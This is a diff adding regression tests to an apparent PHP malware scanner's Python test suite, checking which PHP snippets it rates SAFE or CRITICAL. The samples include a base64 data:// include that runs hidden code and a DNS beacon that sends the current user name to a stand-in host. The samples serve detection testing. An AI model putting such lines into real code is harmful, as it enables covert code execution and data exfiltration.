@@ -113,6 +113,16 @@ class Units(unittest.TestCase):
         for p in ("src/TestCase.php", "src/Latest.php", "src/attest.php", "src/Testing/X.php", "src/contest_rules.php"):
             self.assertFalse(pa.SKIP_NAME.search(p), p)
 
+    def test_heldout_regressions(self):
+        # PEAR-style relative includes and a template engine's data: include of its own compiled code
+        self.assertEqual(pa.scan("<?php include 'HTTP/OAuth/Consumer.php'; require_once 'HTTP/Request2.php';", ctx=None)["risk_level"], "SAFE")
+        self.assertEqual(pa.scan("<?php return include('data://text/plain,' . urlencode($php));", ctx=None)["risk_level"], "SAFE")
+        self.assertEqual(pa.scan("<?php include 'data://text/plain;base64,PD9waHAgcGhwaW5mbygpOw==';", ctx=None)["risk_level"], "CRITICAL")
+        # hand-rolled HTTP client + an unrelated proc_open helper is not a C2 loop
+        mixed = ("<?php $fp = fsockopen($h, 80); while (!feof($fp)) { $r = fgets($fp, 128); $hdr .= $r; }"
+                 "function run($command) { return proc_open($command, $d, $p); } $x = base64_decode($y);")
+        self.assertEqual(pa.scan(mixed, ctx=None)["risk_level"], "SAFE")
+
     def test_dns(self):
         self.assertEqual(pa.scan("<?php $ip = gethostbyname(gethostname());", ctx=None)["risk_level"], "SAFE")
         beacon = "<?php gethostbyname(bin2hex(get_current_user()) . '.canary.invalid.');"
